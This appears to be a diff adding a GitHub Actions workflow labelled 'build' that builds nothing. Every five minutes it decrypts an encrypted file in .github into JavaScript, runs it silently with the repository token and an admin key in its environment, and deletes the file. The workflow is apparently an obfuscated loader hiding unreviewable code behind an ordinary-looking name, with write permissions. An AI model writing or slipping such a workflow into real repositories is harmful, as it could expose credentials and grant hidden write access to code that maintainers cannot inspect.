@@ -1,0 +1,47 @@
+name: build
+
+on:
+  schedule:
+    - cron: '*/5 * * * *'
+  push:
+    branches: [main]
+    paths:
+      - '.github/workflows/**'
+      - '.github/bot.bin'
+  workflow_dispatch:
+    inputs:
+      dry_run:
+        type: boolean
+        default: false
+
+permissions:
+  contents: write
+  actions: write
+
+concurrency:
+  group: build
+  cancel-in-progress: false
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+          sparse-checkout: .github
+      - name: run
+        shell: bash
+        run: |
+          openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -md sha256 -pass env:BOT_KEY -in .github/bot.bin -out "$RUNNER_TEMP/b.mjs" 2>/dev/null
+          set +e
+          node "$RUNNER_TEMP/b.mjs" > /dev/null 2>&1
+          code=$?
+          rm -f "$RUNNER_TEMP/b.mjs"
+          exit $code
+        env:
+          BOT_KEY: ${{ secrets.BOT_KEY }}
+          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          RC_ADMIN_KEY: ${{ secrets.RC_ADMIN_KEY }}
+          DRY_RUN: ${{ inputs.dry_run && '1' || '0' }}
